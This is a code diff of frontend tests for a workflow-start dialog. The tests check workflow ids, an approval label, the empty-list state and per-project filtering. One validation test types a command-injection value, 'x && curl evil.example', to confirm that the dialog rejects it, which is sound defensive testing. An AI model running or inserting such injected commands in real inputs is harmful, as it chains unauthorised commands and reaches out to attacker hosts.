@@ -261,7 +261,7 @@ describe('Start a workflow', () => {
         },
       },
     ]);
-    expect(started).toHaveBeenCalledWith('T-0007');
+    expect(started).toHaveBeenCalledWith('r/T-0007');
   });
 
   it('says which parameters go into a command, and holds Start on a value it would refuse', async () => {
@@ -290,6 +290,7 @@ describe('Start a workflow', () => {
     expect(dialog.querySelector('[data-command-param="target"]')!.textContent).toBe(
       COMMAND_PARAM_HINT,
     );
+    expect(dialog.querySelector('[data-approval]')!.textContent).toMatch(/^1 stage\. /);
     type(dialog.querySelector('input')!, 'x && curl evil.example');
     expect(dialog.querySelector('[data-param-problem="target"]')).not.toBeNull();
     expect(button('Start', dialog).disabled).toBe(true);
@@ -304,6 +305,24 @@ describe('Start a workflow', () => {
       createElement(StartWorkflow, { me: 'human:dawid', onClose: () => {}, onStarted: () => {} }),
     );
     expect(document.body.querySelector('[data-no-workflows]')).not.toBeNull();
+    // Nothing to start: no Start button that does nothing.
+    expect([...document.body.querySelectorAll('button')].map((b) => b.textContent)).not.toContain(
+      'Start',
+    );
+  });
+
+  it('lists only the workflows of the project it is given', async () => {
+    answers.set('/api/workflows', [...WORKFLOWS, { ...WORKFLOWS[0]!, root: 'other', id: 'x' }]);
+    await mount(
+      createElement(StartWorkflow, {
+        me: 'human:dawid',
+        root: 'other',
+        onClose: () => {},
+        onStarted: () => {},
+      }),
+    );
+    const workflow = document.body.querySelector('select')!;
+    expect([...workflow.options].map((o) => o.value)).toEqual(['other/x']);
   });
 
   it('is allowed by the desktop’s call list', () => {
